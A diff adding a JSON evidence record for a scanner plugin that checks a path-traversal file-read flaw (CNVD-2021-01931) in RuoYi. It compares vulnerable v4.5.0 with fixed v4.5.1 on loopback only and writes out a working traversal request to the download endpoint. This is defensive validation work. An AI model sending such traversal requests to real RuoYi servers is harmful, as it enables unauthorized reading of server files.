@@ -1,0 +1,91 @@
+{
+  "schema": 1,
+  "cve": "CNVD-2021-01931",
+  "draft_id": "cnvd_2021_01931_file_read",
+  "template": "path_traversal_read",
+  "plugin_sha256": "88f2b0b1b0221dae475ac00bb5b4985f4e80b7cd2263a865022d10581801de29",
+  "captured_at": "2026-12-27T09:40:22.482926+00:00",
+  "target_scope": "loopback_only",
+  "verify_method": "真实 RuoYi v4.5.0（路径穿越漏洞版）vs v4.5.1（官方修复版，checkAllowDownload 拦截 ..）",
+  "evidence_role": "real_response",
+  "verified": true,
+  "tier": "C_real_bidirectional",
+  "limitations": [
+    "仅本地回环地址验证（127.0.0.1），未访问任何外部目标",
+    "使用本地独立 MySQL 测试库与探测账号；为使自动化登录可复现，登录链使用项目自带验证码 OCR",
+    "真实响应抓包仅保存状态码/关键标记/脱敏摘要与 body 哈希，不保存完整会话 Cookie 与账号口令"
+  ],
+  "vulnerable": {
+    "version": "4.5.0",
+    "source": "RuoYi 官方标签 v4.5.0（源码编译，JDK8 + 独立 MySQL）",
+    "target": "http://127.0.0.1:18120/",
+    "expected": "CONFIRMED",
+    "http_capture": {
+      "target": "http://127.0.0.1:18120/",
+      "captured_at": "2026-12-27T09:40:22.501583+00:00",
+      "account": "admin",
+      "direct_status": "CONFIRMED",
+      "direct_evidence": "探测账号 admin 通过下载接口路径穿越读取到约定标记内容",
+      "responses": {
+        "download": {
+          "path": "/common/download/resource",
+          "request": "http://127.0.0.1:18120/common/download/resource?resource=/profile/../factory_traversal_marker.txt",
+          "marker": "RUOYI_FACTORY_TRAVERSAL_MARKER_20261227",
+          "marker_found": true,
+          "http_status": 200,
+          "content_type": "application/octet-stream",
+          "body_sha256": "a3ca9c040feba82ab5a67a97cf6184b34ba3e1f449c76da783920dd9f5bf6f51",
+          "body_excerpt": "RUOYI_FACTORY_TRAVERSAL_MARKER_20261227\r\n"
+        }
+      },
+      "login": {
+        "ok": true,
+        "reason": "ok",
+        "auth_base": "",
+        "auth_login_url": "http://127.0.0.1:18120/login"
+      }
+    },
+    "plugin_status": "CONFIRMED",
+    "plugin_evidence": "探测账号 admin 通过下载接口路径穿越读取到标记文件内容",
+    "plugin_unknown_reason": "",
+    "plugin_error": "",
+    "plugin_blocked_events": []
+  },
+  "fixed": {
+    "version": "4.5.1",
+    "source": "RuoYi 官方标签 v4.5.1（含官方修复提交 18f6366f2e）",
+    "target": "http://127.0.0.1:18121/",
+    "expected": "SAFE",
+    "http_capture": {
+      "target": "http://127.0.0.1:18121/",
+      "captured_at": "2026-12-27T09:40:24.969727+00:00",
+      "account": "admin",
+      "direct_status": "SAFE",
+      "direct_evidence": "路径穿越请求未返回约定标记（路径穿越被拦截或无回显）",
+      "responses": {
+        "download": {
+          "path": "/common/download/resource",
+          "request": "http://127.0.0.1:18121/common/download/resource?resource=/profile/../factory_traversal_marker.txt",
+          "marker": "RUOYI_FACTORY_TRAVERSAL_MARKER_20261227",
+          "marker_found": false,
+          "http_status": 200,
+          "content_type": "",
+          "body_sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+          "body_excerpt": ""
+        }
+      },
+      "login": {
+        "ok": true,
+        "reason": "ok",
+        "auth_base": "",
+        "auth_login_url": "http://127.0.0.1:18121/login"
+      }
+    },
+    "plugin_status": "SAFE",
+    "plugin_evidence": "探测账号 admin 路径穿越请求未返回约定标记（HTTP 200）",
+    "plugin_unknown_reason": "",
+    "plugin_error": "",
+    "plugin_blocked_events": []
+  },
+  "verification_level": "real_target_verified"
+}
